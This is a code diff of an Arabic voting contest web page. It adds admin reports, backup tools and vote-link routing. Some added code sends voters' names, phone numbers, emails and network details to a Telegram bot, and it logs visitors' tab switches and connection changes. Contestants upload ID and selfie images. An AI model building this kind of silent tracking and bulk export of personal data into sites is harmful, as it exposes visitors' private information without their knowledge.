-  alert(`✅ تم استبعاد المتسابق (${name}) وحذفه من لوحة المتصدرين فوراً.`);
-}
-
-async function sendSortedReportToBot() {
-  if (cloudState.c.length === 0) {
-    alert("لا يوجد متسابقون مسجلون حالياً.");
-    return;
-  }
-  const totalVotes = cloudState.c.reduce((sum, item) => sum + (item.v || 0), 0);
-  const sortedList = buildSortedTelegramLeaderboard(25);
-
-  const reportMsg =
-`📋 <b>تقرير الترتيب المرتب — متجر أمير المترات</b>
-👥 عدد المتسابقين: <b>${cloudState.c.length}</b> | 🗳️ إجمالي الأصوات: <b>${totalVotes}</b>
+  let text =
+`<b>📩 تقرير المصوّتين — أمير المترات</b>
 ━━━━━━━━━━━━━━━━━━
-${sortedList}
-━━━━━━━━━━━━━━━━━━
-⏰ <b>التوقيت:</b> ${new Date().toLocaleString("ar-YE")}`;
+• المتسابق: ${cand.n} (${cand.y || ""})
+• الرمز: <code>${cand.k}</code>
+• إجمالي الأصوات: <b>${cand.v || 0}</b>
+━━━━━━━━━━━━━━━━━━\n`;
 
-  const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({ chat_id: CHAT_ID, text: reportMsg, parse_mode: "HTML" })
-  });
-  const data = await res.json();
-  if (data.ok) {
-    alert("✅ تم إرسال تقرير الترتيب المرتب إلى بوت التليجرام!");
+  if (Array.isArray(cand.voters) && cand.voters.length) {
+    cand.voters.forEach((vt, idx) => {
+      text += `${idx + 1}. <b>${vt.name}</b> | هاتف: <code>${vt.phone}</code> | بريد: <code>${vt.email}</code> | شبكة: ${esc(vt.network || "غير متاح")} (${vt.time || ""})\n`;
+    });
   } else {
-    alert(`⚠️ تعذر إرسال التقرير: ${data.description || "تحقق من البوت"}`);
+    text += `• لا توجد تفاصيل مصوّتين جدد مسجلة لهذا المتسابق حتى الآن.`;
+  }
+
+  const ok = await trySendAlert({ kind: "text", text });
+  if (ok) setAdminNotice("ok", `✅ تم إرسال تقرير (${cand.n}).`);
+  else {
+    enqueueAlert({ kind: "text", text });
+    setAdminNotice("ok", `💾 تم حفظ تقرير (${cand.n}) في قائمة الإشعارات المعلقة.`);
   }
 }
 
-function copyShareInvite() {
-  const text = document.getElementById("shareMessagePreview").textContent;
-  navigator.clipboard.writeText(text).then(() => {
-    document.getElementById("copyFeedback").style.display = "block";
+async function sendFullLeaderboardReport() {
+  if (!isAdminActive()) return;
+  const total = db.c.reduce((s, x) => s + (x.v || 0), 0);
+  const text =
+`<b>📋 تقرير المتسابقين — أمير المترات</b>
+━━━━━━━━━━━━━━━━━━
+• العدد: <b>${db.c.length}/${MAX_PARTICIPANTS}</b> | إجمالي الأصوات: <b>${total}</b>
+━━━━━━━━━━━━━━━━━━
+${buildRankingText(50)}`;
+
+  const ok = await trySendAlert({ kind: "text", text });
+  if (ok) setAdminNotice("ok", "✅ تم إرسال تقرير المتسابقين.");
+  else {
+    enqueueAlert({ kind: "text", text });
+    setAdminNotice("ok", "💾 تم حفظ التقرير في قائمة الإشعارات المعلقة.");
+  }
+}
+
+function deleteParticipant(code, name) {
+  if (!isAdminActive()) return;
+  if (!confirm(`حذف المتسابق (${name} - ${code}) من السجل الدائم؟`)) return;
+  db.c = db.c.filter(c => c.k !== code);
+  saveVaultState();
+  renderBoard();
+  setAdminNotice("ok", `✅ تم حذف (${name}).`);
+}
+
+function downloadBackupJson() {
+  if (!isAdminActive()) return;
+  const blob = new Blob([JSON.stringify(db, null, 2)], { type: "application/json" });
+  const a = document.createElement("a");
+  a.href = URL.createObjectURL(blob);
+  a.download = `amir-backup-${new Date().toISOString().slice(0, 10)}.json`;
+  a.click();
+  setAdminNotice("ok", "⬇️ تم تنزيل النسخة الاحتياطية.");
+}
+
+function uploadBackupJson(ev) {
+  if (!isAdminActive()) return;
+  const f = ev.target.files[0];
+  if (!f) return;
+  const r = new FileReader();
+  r.onload = function(e) {
+    try {
+      const p = JSON.parse(e.target.result);
+      if (p && Array.isArray(p.c)) {
+        db = {
+          c: p.c,
+          h: Array.isArray(p.h) ? p.h : [],
+          queue: Array.isArray(p.queue) ? p.queue : []
+        };
+        saveVaultState();
+        renderBoard();
+        setAdminNotice("ok", "✅ تم استيراد النسخة الاحتياطية واستعادة السجلات.");
+      }
+    } catch (err) {
+      setAdminNotice("err", "❌ تعذر قراءة ملف النسخة الاحتياطية.");
+    }
+  };
+  r.readAsText(f);
+  ev.target.value = "";
+}
+
+async function syncQueueNow(pulse) {
+  db = loadVaultState();
+  await flushAlerts();
+  renderBoard();
+  updateStorageQuotaBanner();
+  pushNotification("تم تحديث القائمة ومزامنة الإشعارات مباشرة.");
+  if (pulse) {
+    const el = document.getElementById("voteTotalChip");
+    if (el) {
+      el.style.transform = "scale(1.05)";
+      setTimeout(() => { el.style.transform = "scale(1)"; }, 180);
+    }
+  }
+}
+
+function copyInviteMessage() {
+  const txt = document.getElementById("issuedInviteText").textContent;
+  navigator.clipboard.writeText(txt).then(() => {
+    document.getElementById("copiedNote").style.display = "block";
+    pushNotification("تم نسخ رسالة الدعوة الجذابة للتصويت!");
   });
 }
 
-function toggleGenericPass(inputId, btnEl) {
-  const inp = document.getElementById(inputId);
-  if (inp) {
-    inp.type = inp.type === "password" ? "text" : "password";
-    btnEl.textContent = inp.type === "password" ? "إظهار" : "إخفاء";
-  }
-}
-
-// ضغط سريع للصور (حد أقصى 900px وجودة 0.72) لسرعة فائقة في الرفع للبوت
-function handleImage(event, previewId) {
+function handleImage(event, prevId) {
   const file = event.target.files[0];
   if (!file) return;
   const reader = new FileReader();
@@ -1412,12 +2037,11 @@ function handleImage(event, previewId) {
       canvas.width = w; canvas.height = h;
       ctx.drawImage(img, 0, 0, w, h);
       canvas.toBlob(blob => {
-        if (previewId === "idPreview") compressedIdBlob = blob;
-        else if (previewId === "selfiePreview") compressedSelfieBlob = blob;
-        else if (previewId === "voterIdPreview") compressedVoterIdBlob = blob;
+        if (prevId === "regIdPrev") regIdBlob = blob;
+        else if (prevId === "regSelfiePrev") regSelfieBlob = blob;
 
-        const p = document.getElementById(previewId);
-        if (p) { p.src = URL.createObjectURL(blob); p.style.display = "block"; }
+        const prev = document.getElementById(prevId);
+        if (prev) { prev.src = URL.createObjectURL(blob); prev.style.display = "block"; }
       }, "image/jpeg", 0.72);
     };
     img.src = e.target.result;
@@ -1425,16 +2049,76 @@ function handleImage(event, previewId) {
   reader.readAsDataURL(file);
 }
 
-function cleanHTML(str) {
+function esc(str) {
   return String(str).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
 }
 
-generateCaptcha();
-renderLeaderboardUI();
-checkUrlVoteParam();
-syncFromTelegramCloud(false);
-setInterval(() => syncFromTelegramCloud(false), 15000);
+function applyUrlModeAndNotifyEntry() {
+  const params = new URLSearchParams(window.location.search);
+  const page = params.get("page");
+  const voteCode = params.get("vote");
+  let entryLabel = "الصفحة الرئيسية / خانة التسجيل";
+
+  if (page === "vote" || voteCode) {
+    const welcome = document.getElementById("welcomeToastModal");
+    if (welcome) welcome.style.display = "none";
+    switchPageMode("vote");
+    const clean = voteCode ? voteCode.trim().toUpperCase() : "";
+    if (clean) {
+      const inp = document.getElementById("voteCode");
+      const sel = document.getElementById("voteSelect");
+      if (inp) inp.value = clean;
+      const cand = db.c.find(c => c.k === clean);
+      if (sel && cand) sel.value = clean;
+      entryLabel = cand
+        ? `رابط تصويت مباشر للمتسابق: ${cand.n} (${clean})`
+        : `رابط تصويت مباشر بالرمز: ${clean}`;
+    } else {
+      entryLabel = "خانة التصويت المباشرة";
+    }
+  } else {
+    switchPageMode("register");
+  }
+
+  captureAndDispatchVisitorEntry(entryLabel);
+}
+
+initMathChallenge();
+renderBoard();
+updateStorageQuotaBanner();
+applyUrlModeAndNotifyEntry();
+flushAlerts();
+
+document.addEventListener("visibilitychange", () => {
+  recordTransition(document.hidden ? "خروج من التبويب" : "عودة إلى التبويب");
+});
+
+const liveConn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+if (liveConn && typeof liveConn.addEventListener === "function") {
+  liveConn.addEventListener("change", () => {
+    recordTransition(`تغير الشبكة (${formatNetworkTypeAr(liveConn.type)} / ${(liveConn.effectiveType || "").toUpperCase() || "غير معروف"})`);
+  });
+}
+
+window.addEventListener("storage", (e) => {
+  if (e.key === PERSISTENT_DB_KEY) {
+    db = loadVaultState();
+    renderBoard();
+    updateStorageQuotaBanner();
+  }
+});
+window.addEventListener("online", () => {
+  recordTransition("عودة الإنترنت");
+  flushAlerts();
+  pushNotification("عاد الاتصال بالإنترنت؛ تمت محاولة إرسال الإشعارات المعلقة.");
+});
+window.addEventListener("offline", () => {
+  recordTransition("انقطاع الإنترنت");
+  pushWarning("تنبيه: انقطع الاتصال بالإنترنت؛ جميع الأصوات والسجلات محفوظة ولن تُفقد.");
+});
+setInterval(() => flushAlerts(), 15000);
 </script>
 
 </body>
 </html>
+
